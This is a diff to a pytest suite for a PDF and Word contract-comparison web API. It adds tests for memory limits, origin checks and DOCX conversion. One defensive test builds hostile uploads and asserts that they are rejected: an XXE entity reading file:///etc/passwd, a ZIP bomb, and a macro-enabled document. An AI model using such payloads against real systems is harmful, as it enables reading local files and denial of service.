@@ -4,14 +4,20 @@ from __future__ import annotations
 
 import asyncio
 import base64
+import ctypes
 import json
 import multiprocessing
 import os
 import random
-import resource
+import sys
 import time
+import unicodedata
 from pathlib import Path
 from typing import Any
+from urllib.parse import unquote
+
+if sys.platform != "win32":
+    import resource
 
 import httpx
 import pymupdf
@@ -24,12 +30,16 @@ from pdf_checker import api as api_module
 from pdf_checker.api import (
     CSP_POLICY,
     SECURITY_HEADERS,
+    STATIC_DIR,
     app,
     create_app,
     read_upload_limited,
+    resolve_static_dir,
 )
+from pdf_checker import security as security_module
+from pdf_checker.docx_converter import DocxConversionResult, DocxConverterInfo
 from pdf_checker.models import ComparisonReport, VisualPageResult
-from pdf_checker.security import MAX_MULTIPART_OVERHEAD, PdfSecurityError
+from pdf_checker.security import MAX_MULTIPART_OVERHEAD, OLE2_MAGIC, PdfSecurityError
 from pdf_checker.service import ComparisonService
 
 
@@ -77,6 +87,8 @@ def test_health_endpoint_and_security_headers(client: TestClient) -> None:
     assert isinstance(body["tesseract_available"], bool)
     assert isinstance(body["tesseract_languages"], list)
     assert all(isinstance(lang, str) for lang in body["tesseract_languages"])
+    assert isinstance(body["docx_converter_available"], bool)
+    assert body["docx_converter_engine"] in (None, "ms_word", "libreoffice")
 
 
 def test_index_and_static_serving_when_assets_exist(tmp_path: Path) -> None:
@@ -770,19 +782,72 @@ _REAL_COMPARE = ComparisonService.compare_pdfs
 _REAL_RENDER = ComparisonService.render_visual_page
 
 
+def _assert_worker_memory_limit_active() -> None:
+    """Assert the spawned PDF worker has a kernel-enforced memory limit active."""
+    if sys.platform == "win32":
+        job_handle = security_module._WORKER_JOB_HANDLE
+        assert job_handle is not None
+        kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
+        kernel32.GetCurrentProcess.argtypes = []
+        kernel32.GetCurrentProcess.restype = ctypes.c_void_p
+        kernel32.IsProcessInJob.argtypes = [
+            ctypes.c_void_p,
+            ctypes.c_void_p,
+            ctypes.POINTER(ctypes.c_int32),
+        ]
+        kernel32.IsProcessInJob.restype = ctypes.c_int32
+        in_job = ctypes.c_int32(0)
+        ok = kernel32.IsProcessInJob(
+            kernel32.GetCurrentProcess(),
+            ctypes.c_void_p(job_handle),
+            ctypes.byref(in_job),
+        )
+        assert ok != 0 and in_job.value != 0
+        return
+
+    soft, hard = resource.getrlimit(resource.RLIMIT_AS)
+    assert soft == hard and soft < resource.RLIM_INFINITY
+
+
+def _assert_process_exited(pid: int) -> None:
+    """Cross-platform check asserting that a worker PID is no longer running."""
+    if sys.platform != "win32":
+        with pytest.raises(ProcessLookupError):
+            os.kill(pid, 0)
+        return
+
+    kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
+    kernel32.OpenProcess.argtypes = [ctypes.c_uint32, ctypes.c_int32, ctypes.c_uint32]
+    kernel32.OpenProcess.restype = ctypes.c_void_p
+    kernel32.GetExitCodeProcess.argtypes = [ctypes.c_void_p, ctypes.POINTER(ctypes.c_uint32)]
+    kernel32.GetExitCodeProcess.restype = ctypes.c_int32
+    kernel32.CloseHandle.argtypes = [ctypes.c_void_p]
+    kernel32.CloseHandle.restype = ctypes.c_int32
+
+    process_query_limited_information = 0x1000
+    still_active = 259
+    handle = kernel32.OpenProcess(process_query_limited_information, 0, pid)
+    if not handle:
+        return
+    try:
+        exit_code = ctypes.c_uint32(0)
+        assert kernel32.GetExitCodeProcess(handle, ctypes.byref(exit_code)) != 0
+        assert exit_code.value != still_active
+    finally:
+        kernel32.CloseHandle(handle)
+
+
 def _compare_in_spawned_child(service: ComparisonService, **kwargs: Any) -> ComparisonReport:
     assert os.getppid() == service.parent_pid
     assert multiprocessing.get_start_method() == "spawn"
-    soft, hard = resource.getrlimit(resource.RLIMIT_AS)
-    assert soft == hard and soft < resource.RLIM_INFINITY
+    _assert_worker_memory_limit_active()
     return _REAL_COMPARE(service, **kwargs)
 
 
 def _render_in_spawned_child(service: ComparisonService, **kwargs: Any) -> VisualPageResult:
     assert os.getppid() == service.parent_pid
     assert multiprocessing.get_start_method() == "spawn"
-    soft, hard = resource.getrlimit(resource.RLIMIT_AS)
-    assert soft == hard and soft < resource.RLIM_INFINITY
+    _assert_worker_memory_limit_active()
     return _REAL_RENDER(service, **kwargs)
 
 
@@ -845,8 +910,7 @@ def test_pdf_worker_failure_reaped_and_next_request_succeeds(
         _assert_security_headers(response)
         if status == 504:
             worker_pid = int(marker.read_text(encoding="ascii"))
-            with pytest.raises(ProcessLookupError):
-                os.kill(worker_pid, 0)
+            _assert_process_exited(worker_pid)
         assert not multiprocessing.active_children()
         assert test_client.post("/api/compare", files=files, data=form).status_code == 200
 
@@ -1003,3 +1067,936 @@ def test_slow_uploads_time_out_without_holding_pdf_worker_slots(
                 _assert_security_headers(response)
 
     asyncio.run(exercise())
+
+
+# ---------------------------------------------------------------------------
+# Frozen Bundle Static Dir Resolution & Dynamic Loopback Port Allowlist
+# ---------------------------------------------------------------------------
+
+
+def test_resolve_static_dir_source_tree_default(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(sys, "frozen", False, raising=False)
+    monkeypatch.delattr(sys, "_MEIPASS", raising=False)
+
+    expected = Path(api_module.__file__).resolve().parent / "static"
+    assert resolve_static_dir() == expected
+    assert STATIC_DIR == expected
+
+
+def test_resolve_static_dir_frozen_priority_order(
+    monkeypatch: pytest.MonkeyPatch, tmp_path: Path,
+) -> None:
+    root = tmp_path.resolve()
+    meipass_dir = root / "_internal"
+    exe_dir = root / "bundle"
+    exe_dir.mkdir(parents=True)
+    fake_exe = exe_dir / "DoubleCheckPDF.exe"
+    fake_exe.write_bytes(b"")
+
+    meipass_pkg_static = meipass_dir / "pdf_checker" / "static"
+    meipass_root_static = meipass_dir / "static"
+    exe_pkg_static = exe_dir / "pdf_checker" / "static"
+    exe_root_static = exe_dir / "static"
+
+    monkeypatch.setattr(sys, "frozen", True, raising=False)
+    monkeypatch.setattr(sys, "_MEIPASS", str(meipass_dir), raising=False)
+    monkeypatch.setattr(sys, "executable", str(fake_exe))
+
+    # 1. No frozen static directories exist -> falls back to source-tree static dir.
+    source_static = Path(api_module.__file__).resolve().parent / "static"
+    assert resolve_static_dir() == source_static
+
+    # 2. exe_dir/static takes precedence over source-tree fallback.
+    exe_root_static.mkdir(parents=True)
+    (exe_root_static / "index.html").write_text("<html>exe-root</html>", encoding="utf-8")
+    assert resolve_static_dir() == exe_root_static
+
+    # 3. exe_dir/pdf_checker/static takes precedence over exe_dir/static.
+    exe_pkg_static.mkdir(parents=True)
+    (exe_pkg_static / "index.html").write_text("<html>exe-pkg</html>", encoding="utf-8")
+    assert resolve_static_dir() == exe_pkg_static
+
+    # 4. _MEIPASS/static takes precedence over exe_dir paths.
+    meipass_root_static.mkdir(parents=True)
+    (meipass_root_static / "index.html").write_text("<html>meipass-root</html>", encoding="utf-8")
+    assert resolve_static_dir() == meipass_root_static
+
+    # 5. _MEIPASS/pdf_checker/static has highest priority and serves via FastAPI.
+    meipass_pkg_static.mkdir(parents=True)
+    (meipass_pkg_static / "index.html").write_text("<html>meipass-pkg</html>", encoding="utf-8")
+    (meipass_pkg_static / "app.js").write_text("// frozen bundle\n", encoding="utf-8")
+    resolved = resolve_static_dir()
+    assert resolved == meipass_pkg_static
+
+    with TestClient(create_app(static_dir=resolved)) as test_client:
+        index_resp = test_client.get("/")
+        assert index_resp.status_code == 200
+        assert "meipass-pkg" in index_resp.text
+        _assert_security_headers(index_resp)
+
+        asset_resp = test_client.get("/static/app.js")
+        assert asset_resp.status_code == 200
+        assert "frozen bundle" in asset_resp.text
+        _assert_security_headers(asset_resp)
+
+
+def test_resolve_static_dir_frozen_without_meipass_uses_exe_dir(
+    monkeypatch: pytest.MonkeyPatch, tmp_path: Path,
+) -> None:
+    exe_dir = (tmp_path / "portable").resolve()
+    exe_dir.mkdir(parents=True)
+    fake_exe = exe_dir / "DoubleCheckPDF.exe"
+    fake_exe.write_bytes(b"")
+    exe_static = exe_dir / "pdf_checker" / "static"
+    exe_static.mkdir(parents=True)
+
+    monkeypatch.setattr(sys, "frozen", True, raising=False)
+    monkeypatch.delattr(sys, "_MEIPASS", raising=False)
+    monkeypatch.setattr(sys, "executable", str(fake_exe))
+
+    assert resolve_static_dir() == exe_static
+
+
+@pytest.mark.parametrize(
+    "origin",
+    [
+        "http://127.0.0.1:49152",
+        "http://localhost:51234",
+        "http://[::1]:51234",
+    ],
+)
+def test_dynamic_non_8000_loopback_ports_allow_health_compare_and_report(
+    origin: str,
+    sample_contract_original_bytes: bytes,
+    sample_contract_identical_bytes: bytes,
+) -> None:
+    with TestClient(create_app(), base_url=origin) as test_client:
+        health_resp = test_client.get("/api/health")
+        assert health_resp.status_code == 200
+        assert health_resp.json()["status"] == "ok"
+        _assert_security_headers(health_resp)
+
+        compare_resp = test_client.post(
+            "/api/compare",
+            headers={"Origin": origin},
+            files=_pdf_files(sample_contract_original_bytes, sample_contract_identical_bytes),
+            data={"ocr_mode": "off", "visual_scope": "none"},
+        )
+        assert compare_resp.status_code == 200
+        _assert_security_headers(compare_resp)
+        report_payload = compare_resp.json()
+        report = ComparisonReport.model_validate(report_payload)
+        assert report.similarity.strict_exact_match is True
+
+        report_resp = test_client.post(
+            "/api/report/html",
+            headers={"Origin": origin},
+            json=report_payload,
+        )
+        assert report_resp.status_code == 200
+        assert report_resp.headers["content-type"].startswith("text/html")
+        _assert_security_headers(report_resp)
+
+
+@pytest.mark.parametrize(
+    ("headers", "status", "code"),
+    [
+        ([(b"host", b"127.0.0.1:0")], 400, "INVALID_HOST"),
+        ([(b"host", b"127.0.0.1:65536")], 400, "INVALID_HOST"),
+        (
+            [(b"host", b"127.0.0.1:49152"), (b"origin", b"http://127.0.0.1:8000")],
+            403,
+            "INVALID_ORIGIN",
+        ),
+        (
+            [(b"host", b"localhost:51234"), (b"origin", b"http://127.0.0.1:51234")],
+            403,
+            "INVALID_ORIGIN",
+        ),
+    ],
+)
+def test_dynamic_port_host_and_origin_mismatches_rejected(
+    headers: list[tuple[bytes, bytes]], status: int, code: str,
+) -> None:
+    actual, body, received = _post_asgi(create_app(), headers, [])
+    assert (actual, body["error_code"], received) == (status, code, 0)
+
+
+# ---------------------------------------------------------------------------
+# Word (.docx) vs PDF — Hybrid 2-Tier REST API Tests
+# ---------------------------------------------------------------------------
+
+
+_DOCX_MIME = "application/vnd.openxmlformats-officedocument.wordprocessingml.document"
+_W_NS = "http://schemas.openxmlformats.org/wordprocessingml/2006/main"
+_R_NS = "http://schemas.openxmlformats.org/officeDocument/2006/relationships"
+_REL_NS = "http://schemas.openxmlformats.org/package/2006/relationships"
+_CT_NS = "http://schemas.openxmlformats.org/package/2006/content-types"
+
+
+def _build_test_docx(
+    paragraphs: list[str],
+    *,
+    extra_body_xml: str = "",
+    extra_parts: dict[str, str | bytes] | None = None,
+    raw_document_xml: str | None = None,
+) -> bytes:
+    import io
+    import zipfile
+    from xml.sax.saxutils import escape as xml_escape
+
+    content_types = (
+        f'<?xml version="1.0" encoding="UTF-8"?>'
+        f'<Types xmlns="{_CT_NS}">'
+        f'<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>'
+        f'<Default Extension="xml" ContentType="application/xml"/>'
+        f'<Override PartName="/word/document.xml" '
+        f'ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/>'
+        f"</Types>"
+    )
+    root_rels = (
+        f'<?xml version="1.0" encoding="UTF-8"?>'
+        f'<Relationships xmlns="{_REL_NS}">'
+        f'<Relationship Id="rId1" '
+        f'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" '
+        f'Target="word/document.xml"/>'
+        f"</Relationships>"
+    )
+    body = "".join(f"<w:p><w:r><w:t>{xml_escape(p)}</w:t></w:r></w:p>" for p in paragraphs)
+    doc_xml = raw_document_xml or (
+        f'<?xml version="1.0" encoding="UTF-8"?>'
+        f'<w:document xmlns:w="{_W_NS}" xmlns:r="{_R_NS}">'
+        f"<w:body>{body}{extra_body_xml}</w:body>"
+        f"</w:document>"
+    )
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr("[Content_Types].xml", content_types)
+        zf.writestr("_rels/.rels", root_rels)
+        zf.writestr("word/document.xml", doc_xml)
+        if extra_parts:
+            for member_name, payload in extra_parts.items():
+                zf.writestr(member_name, payload)
+    return buf.getvalue()
+
+
+def _docx_and_pdf_files(
+    orig_bytes: bytes,
+    mod_bytes: bytes,
+    orig_name: str = "hop_dong_goc.docx",
+    mod_name: str = "hop_dong_tra_ve.pdf",
+) -> dict[str, tuple[str, bytes, str]]:
+    return {
+        "original_file": (orig_name, orig_bytes, _DOCX_MIME),
+        "modified_file": (mod_name, mod_bytes, "application/pdf"),
+    }
+
+
+def test_health_reports_docx_converter_without_spawning_subprocess(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    import subprocess as stdlib_subprocess
+
+    def _forbid_spawn(*args: Any, **kwargs: Any) -> Any:
+        pytest.fail("detect_docx_converter() in GET /api/health must not spawn subprocesses")
+
+    # 1. Verify the real detect_docx_converter() path in /api/health never spawns Word/LibreOffice.
+    monkeypatch.setattr(api_module, "check_tesseract_availability", lambda: (False, []))
+    monkeypatch.setattr(stdlib_subprocess, "Popen", _forbid_spawn)
+    monkeypatch.setattr(stdlib_subprocess, "run", _forbid_spawn)
+
+    with TestClient(create_app()) as test_client:
+        resp_real = test_client.get("/api/health")
+    assert resp_real.status_code == 200
+    _assert_security_headers(resp_real)
+    real_body = resp_real.json()
+    assert isinstance(real_body["docx_converter_available"], bool)
+    assert real_body["docx_converter_engine"] in (None, "ms_word", "libreoffice")
+
+    # 2. Verify explicit available (ms_word) and unavailable payloads.
+    monkeypatch.setattr(
+        api_module,
+        "detect_docx_converter",
+        lambda: DocxConverterInfo(
+            available=True,
+            engine="ms_word",
+            executable_path=r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+        ),
+    )
+    with TestClient(create_app()) as test_client:
+        resp = test_client.get("/api/health")
+    assert resp.status_code == 200
+    _assert_security_headers(resp)
+    body = resp.json()
+    assert body["docx_converter_available"] is True
+    assert body["docx_converter_engine"] == "ms_word"
+
+    monkeypatch.setattr(
+        api_module,
+        "detect_docx_converter",
+        lambda: DocxConverterInfo(available=False, engine=None, executable_path=None),
+    )
+    with TestClient(create_app()) as test_client:
+        resp_none = test_client.get("/api/health")
+    assert resp_none.status_code == 200
+    body_none = resp_none.json()
+    assert body_none["docx_converter_available"] is False
+    assert body_none["docx_converter_engine"] is None
+
+
+def test_compare_docx_tier1_hybrid_runs_converter_outside_worker_and_safe_exact_match(
+    monkeypatch: pytest.MonkeyPatch,
+    make_digital_pdf: Any,
+) -> None:
+    lines = [
+        "HỢP ĐỒNG CUNG CẤP DỊCH VỤ SỐ 01/2026",
+        "Tổng giá trị hợp đồng là 500.000.000 VNĐ.",
+    ]
+    docx_bytes = _build_test_docx(lines)
+    pdf_bytes = make_digital_pdf(["\n".join(lines)])
+
+    parent_pid = os.getpid()
+    converter_pids: list[int] = []
+
+    def fake_convert(data: bytes, **kwargs: Any) -> DocxConversionResult:
+        converter_pids.append(os.getpid())
+        assert kwargs.get("skip_preflight") is True
+        assert kwargs.get("cancel_event") is not None
+        return DocxConversionResult(
+            success=True,
+            engine="libreoffice",
+            pdf_bytes=pdf_bytes,
+        )
+
+    monkeypatch.setattr(api_module, "convert_docx_to_pdf", fake_convert)
+
+    with TestClient(create_app()) as test_client:
+        resp = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(docx_bytes, pdf_bytes),
+            data={
+                "ocr_mode": "off",
+                "ocr_lang": "vie+eng",
+                "visual_scope": "changed_only",
+                "visual_dpi": "96",
+                "docx_mode": "auto",
+            },
+        )
+    assert resp.status_code == 200, resp.text
+    _assert_security_headers(resp)
+    # Converter MUST run in parent process (outside 1 GiB PdfWorker RLIMIT_AS).
+    assert converter_pids == [parent_pid]
+
+    report = ComparisonReport.model_validate(resp.json())
+    assert report.verdict.value == "SAFE_EXACT_MATCH"
+    assert report.metadata.comparison_mode == "docx_via_pdf"
+    assert report.metadata.original_format == "docx"
+    assert report.metadata.modified_format == "pdf"
+    assert report.metadata.docx_mode.value == "auto"
+    assert report.metadata.docx_converter_engine == "libreoffice"
+    assert report.metadata.checks.visual_diff_applicable is True
+    assert report.metadata.checks.visual_status == "completed"
+
+
+def test_compare_docx_tier2_text_only_and_auto_fallback(
+    monkeypatch: pytest.MonkeyPatch,
+    make_digital_pdf: Any,
+) -> None:
+    lines = [
+        "HỢP ĐỒNG DỊCH VỤ PHẦN MỀM",
+        "Tổng giá trị hợp đồng là 500.000.000 VNĐ.",
+    ]
+    docx_bytes = _build_test_docx(lines)
+    matching_pdf = make_digital_pdf(["\n".join(lines)])
+    tampered_pdf = make_digital_pdf(["\n".join([lines[0], "Tổng giá trị hợp đồng là 750.000.000 VNĐ."])])
+
+    convert_calls: list[int] = []
+
+    def fail_if_called(*args: Any, **kwargs: Any) -> DocxConversionResult:
+        convert_calls.append(1)
+        return DocxConversionResult(
+            success=False,
+            engine=None,
+            warning="Không tìm thấy Word/LibreOffice; tự động lùi về văn bản thuần.",
+            error_code="DOCX_CONVERTER_UNAVAILABLE",
+        )
+
+    monkeypatch.setattr(api_module, "convert_docx_to_pdf", fail_if_called)
+
+    with TestClient(create_app()) as test_client:
+        # 1. Explicit docx_mode=text_only never invokes converter
+        resp_text = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(docx_bytes, matching_pdf),
+            data={
+                "ocr_mode": "off",
+                "visual_scope": "changed_only",
+                "visual_dpi": "72",
+                "docx_mode": "text_only",
+            },
+        )
+        assert resp_text.status_code == 200, resp_text.text
+        _assert_security_headers(resp_text)
+        assert convert_calls == []
+
+        report_text = ComparisonReport.model_validate(resp_text.json())
+        assert report_text.verdict.value == "REVIEW_REQUIRED"
+        assert report_text.metadata.comparison_mode == "docx_vs_pdf"
+        assert report_text.metadata.docx_mode.value == "text_only"
+        assert report_text.metadata.docx_converter_engine is None
+        assert report_text.metadata.original_page_count == 0
+        assert report_text.metadata.page_count_diff == 0
+        assert report_text.metadata.checks.visual_diff_applicable is False
+        assert report_text.metadata.checks.visual_status == "skipped_docx_source"
+        assert len(report_text.visual_pages) == 1
+        assert report_text.visual_pages[0].original_png_b64 is None
+        assert report_text.visual_pages[0].diff_png_b64 is None
+        assert report_text.visual_pages[0].modified_png_b64 is not None
+        assert base64.b64decode(report_text.visual_pages[0].modified_png_b64).startswith(b"\x89PNG\r\n\x1a\n")
+
+        # 2. docx_mode=auto gracefully falls back to Tier 2 when converter unavailable
+        resp_fb = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(docx_bytes, tampered_pdf),
+            data={
+                "ocr_mode": "off",
+                "visual_scope": "none",
+                "docx_mode": "auto",
+            },
+        )
+        assert resp_fb.status_code == 200, resp_fb.text
+        assert len(convert_calls) == 1
+        report_fb = ComparisonReport.model_validate(resp_fb.json())
+        assert report_fb.verdict.value == "HIGH_RISK_ALERT"
+        assert report_fb.metadata.comparison_mode == "docx_vs_pdf"
+        assert report_fb.risk_summary.critical >= 1
+        assert any("lùi về văn bản thuần" in w for w in report_fb.metadata.warnings)
+
+        # 3. Invalid docx_mode -> 422 VALIDATION_ERROR
+        resp_invalid = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(docx_bytes, matching_pdf),
+            data={"docx_mode": "invalid_docx_mode"},
+        )
+        assert resp_invalid.status_code == 422
+        assert resp_invalid.json()["error_code"] == "VALIDATION_ERROR"
+
+
+def test_compare_docx_security_and_error_status_codes(
+    monkeypatch: pytest.MonkeyPatch,
+    sample_contract_original_bytes: bytes,
+) -> None:
+    def _forbid_convert(*args: Any, **kwargs: Any) -> Any:
+        pytest.fail("Converter must never be called for rejected DOCX payloads")
+
+    monkeypatch.setattr(api_module, "convert_docx_to_pdf", _forbid_convert)
+
+    valid_docx = _build_test_docx(["Hợp đồng thử nghiệm."])
+    legacy_doc = OLE2_MAGIC + b"\x00" * 32 + "WordDocument".encode("utf-16-le") + b"\x00" * 32
+    encrypted_docx = OLE2_MAGIC + b"\x00" * 32 + "EncryptedPackage".encode("utf-16-le") + b"\x00" * 32
+    macro_docx = _build_test_docx(["Macro doc"], extra_parts={"word/vbaProject.bin": b"VBA_STUB"})
+    xxe_docx = _build_test_docx(
+        [],
+        raw_document_xml=(
+            '<?xml version="1.0" encoding="UTF-8"?>'
+            '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+            f'<w:document xmlns:w="{_W_NS}"><w:body><w:p><w:r><w:t>&xxe;</w:t></w:r></w:p></w:body></w:document>'
+        ),
+    )
+    # ZIP bomb: single highly compressible member exceeding 100:1 compression ratio (>64 KiB)
+    zip_bomb_docx = _build_test_docx(["Normal"], extra_parts={"word/padding.xml": b"A" * (2 * 1024 * 1024)})
+
+    with TestClient(create_app()) as test_client:
+        # 1. Legacy .doc -> 400 UNSUPPORTED_DOC_FORMAT
+        r_doc = test_client.post(
+            "/api/compare",
+            files={
+                "original_file": ("legacy.doc", legacy_doc, "application/msword"),
+                "modified_file": ("mod.pdf", sample_contract_original_bytes, "application/pdf"),
+            },
+        )
+        assert r_doc.status_code == 400
+        _assert_security_headers(r_doc)
+        assert r_doc.json()["error_code"] == "UNSUPPORTED_DOC_FORMAT"
+
+        # 2. Macro .docm / vbaProject.bin -> 422 MACRO_ENABLED_DOCX
+        r_docm = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(macro_docx, sample_contract_original_bytes, orig_name="evil.docm"),
+        )
+        assert r_docm.status_code == 422
+        _assert_security_headers(r_docm)
+        assert r_docm.json()["error_code"] == "MACRO_ENABLED_DOCX"
+
+        r_vba = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(macro_docx, sample_contract_original_bytes, orig_name="disguised.docx"),
+        )
+        assert r_vba.status_code == 422
+        assert r_vba.json()["error_code"] == "MACRO_ENABLED_DOCX"
+
+        # 3. Encrypted OLE2 .docx -> 422 ENCRYPTED_DOCX
+        r_enc = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(encrypted_docx, sample_contract_original_bytes, orig_name="locked.docx"),
+        )
+        assert r_enc.status_code == 422
+        _assert_security_headers(r_enc)
+        assert r_enc.json()["error_code"] == "ENCRYPTED_DOCX"
+
+        # 4. Invalid magic with .docx extension -> 400 INVALID_DOCX_MAGIC
+        r_magic = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(b"not a zip file", sample_contract_original_bytes, orig_name="fake.docx"),
+        )
+        assert r_magic.status_code == 400
+        assert r_magic.json()["error_code"] == "INVALID_DOCX_MAGIC"
+
+        # 5. XXE inside Phase 1 PdfWorker -> 400 CORRUPT_DOCX (never reaches converter)
+        r_xxe = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(xxe_docx, sample_contract_original_bytes, orig_name="xxe.docx"),
+        )
+        assert r_xxe.status_code == 400
+        assert r_xxe.json()["error_code"] == "CORRUPT_DOCX"
+
+        # 6. ZIP bomb inside Phase 1 PdfWorker -> 413 DOCX_RESOURCE_LIMIT (never reaches converter)
+        r_bomb = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(zip_bomb_docx, sample_contract_original_bytes, orig_name="bomb.docx"),
+        )
+        assert r_bomb.status_code == 413
+        assert r_bomb.json()["error_code"] == "DOCX_RESOURCE_LIMIT"
+
+        # 7. .docx or .doc sent to modified_file -> 400 MODIFIED_MUST_BE_PDF
+        r_mod_docx = test_client.post(
+            "/api/compare",
+            files={
+                "original_file": ("orig.pdf", sample_contract_original_bytes, "application/pdf"),
+                "modified_file": ("wrong_side.docx", valid_docx, _DOCX_MIME),
+            },
+        )
+        assert r_mod_docx.status_code == 400
+        _assert_security_headers(r_mod_docx)
+        assert r_mod_docx.json()["error_code"] == "MODIFIED_MUST_BE_PDF"
+
+        r_mod_doc = test_client.post(
+            "/api/compare",
+            files={
+                "original_file": ("orig.pdf", sample_contract_original_bytes, "application/pdf"),
+                "modified_file": ("wrong_side.doc", legacy_doc, "application/msword"),
+            },
+        )
+        assert r_mod_doc.status_code == 400
+        assert r_mod_doc.json()["error_code"] == "MODIFIED_MUST_BE_PDF"
+
+
+def test_compare_docx_phase2_disconnect_cancels_converter(
+    monkeypatch: pytest.MonkeyPatch,
+    sample_contract_original_bytes: bytes,
+) -> None:
+    import threading
+
+    started = threading.Event()
+    cancelled = threading.Event()
+
+    def slow_convert(data: bytes, **kwargs: Any) -> DocxConversionResult:
+        cancel_event = kwargs["cancel_event"]
+        started.set()
+        if cancel_event.wait(timeout=5.0):
+            cancelled.set()
+        return DocxConversionResult(success=False, engine="libreoffice", error_code="DOCX_CONVERSION_CANCELLED")
+
+    monkeypatch.setattr(api_module, "convert_docx_to_pdf", slow_convert)
+
+    docx_bytes = _build_test_docx(["Cancel test."])
+    boundary = b"----testboundary123"
+    body = (
+        b"--" + boundary + b'\r\nContent-Disposition: form-data; name="original_file"; filename="a.docx"\r\n'
+        b"Content-Type: " + _DOCX_MIME.encode("ascii") + b"\r\n\r\n" + docx_bytes + b"\r\n"
+        b"--" + boundary + b'\r\nContent-Disposition: form-data; name="modified_file"; filename="b.pdf"\r\n'
+        b"Content-Type: application/pdf\r\n\r\n" + sample_contract_original_bytes + b"\r\n"
+        b"--" + boundary + b'\r\nContent-Disposition: form-data; name="ocr_mode"\r\n\r\noff\r\n'
+        b"--" + boundary + b"--\r\n"
+    )
+
+    test_app = create_app()
+
+    async def exercise() -> None:
+        sent_body = False
+        sent_messages: list[dict[str, Any]] = []
+
+        async def receive() -> dict[str, Any]:
+            nonlocal sent_body
+            if not sent_body:
+                sent_body = True
+                return {"type": "http.request", "body": body, "more_body": False}
+            # Wait until converter starts, then simulate client disconnect.
+            while not started.is_set():
+                await asyncio.sleep(0.02)
+            return {"type": "http.disconnect"}
+
+        async def send(message: dict[str, Any]) -> None:
+            sent_messages.append(message)
+
+        await test_app(
+            {
+                "type": "http",
+                "asgi": {"version": "3.0"},
+                "http_version": "1.1",
+                "method": "POST",
+                "scheme": "http",
+                "path": "/api/compare",
+                "root_path": "",
+                "query_string": b"",
+                "headers": [
+                    (b"host", b"testserver"),
+                    (b"content-type", b"multipart/form-data; boundary=" + boundary),
+                ],
+            },
+            receive,
+            send,
+        )
+
+    asyncio.run(exercise())
+    assert started.is_set()
+    assert cancelled.is_set()
+    # Slots must be released cleanly after disconnect so a subsequent request works.
+    assert test_app.state.pdf_slots.acquire(blocking=False)
+    test_app.state.pdf_slots.release()
+
+
+def test_visual_page_docx_preview_only_and_tier1_conversion(
+    monkeypatch: pytest.MonkeyPatch,
+    sample_contract_original_bytes: bytes,
+    sample_contract_stamped_bytes: bytes,
+) -> None:
+    docx_bytes = _build_test_docx(["Hợp đồng dịch vụ."])
+
+    # 1. preview_only=true with docx original (no page_original) -> clean PDF preview, no converter called
+    def _forbid_convert(*args: Any, **kwargs: Any) -> Any:
+        pytest.fail("Converter must not run in preview_only mode")
+
+    monkeypatch.setattr(api_module, "convert_docx_to_pdf", _forbid_convert)
+
+    with TestClient(create_app()) as test_client:
+        resp_prev = test_client.post(
+            "/api/visual-page",
+            files=_docx_and_pdf_files(docx_bytes, sample_contract_stamped_bytes),
+            data={"page_modified": "2", "dpi": "96", "preview_only": "true"},
+        )
+        assert resp_prev.status_code == 200, resp_prev.text
+        _assert_security_headers(resp_prev)
+        vp = VisualPageResult.model_validate(resp_prev.json())
+        assert vp.page_original is None
+        assert vp.page_modified == 2
+        assert vp.has_visual_diff is False
+        assert vp.original_png_b64 is None
+        assert vp.diff_png_b64 is None
+        assert vp.modified_png_b64 is not None
+        assert base64.b64decode(vp.modified_png_b64).startswith(b"\x89PNG\r\n\x1a\n")
+
+        # 2. preview_only=true with only modified_file uploaded (original_file omitted)
+        resp_mod_only = test_client.post(
+            "/api/visual-page",
+            files={"modified_file": ("signed.pdf", sample_contract_stamped_bytes, "application/pdf")},
+            data={"page_modified": "1", "dpi": "72", "preview_only": "true"},
+        )
+        assert resp_mod_only.status_code == 200
+        vp_only = VisualPageResult.model_validate(resp_mod_only.json())
+        assert vp_only.page_modified == 1
+        assert vp_only.original_png_b64 is None
+        assert vp_only.modified_png_b64 is not None
+
+        # 3. preview_only=true + page_original on docx -> 400 VISUAL_DIFF_UNSUPPORTED_FOR_DOCX
+        resp_prev_orig = test_client.post(
+            "/api/visual-page",
+            files=_docx_and_pdf_files(docx_bytes, sample_contract_stamped_bytes),
+            data={"page_original": "1", "page_modified": "1", "preview_only": "true"},
+        )
+        assert resp_prev_orig.status_code == 400
+        assert resp_prev_orig.json()["error_code"] == "VISUAL_DIFF_UNSUPPORTED_FOR_DOCX"
+
+        # 4. preview_only=true + page_original on PDF -> 400 INVALID_PAGE_NUMBER
+        resp_pdf_prev_orig = test_client.post(
+            "/api/visual-page",
+            files=_pdf_files(sample_contract_original_bytes, sample_contract_stamped_bytes),
+            data={"page_original": "1", "page_modified": "1", "preview_only": "true"},
+        )
+        assert resp_pdf_prev_orig.status_code == 400
+        assert resp_pdf_prev_orig.json()["error_code"] == "INVALID_PAGE_NUMBER"
+
+        # 5. modified_file=.docx -> 400 MODIFIED_MUST_BE_PDF
+        resp_mod_docx = test_client.post(
+            "/api/visual-page",
+            files={
+                "original_file": ("orig.pdf", sample_contract_original_bytes, "application/pdf"),
+                "modified_file": ("bad.docx", docx_bytes, _DOCX_MIME),
+            },
+            data={"page_original": "1", "page_modified": "1"},
+        )
+        assert resp_mod_docx.status_code == 400
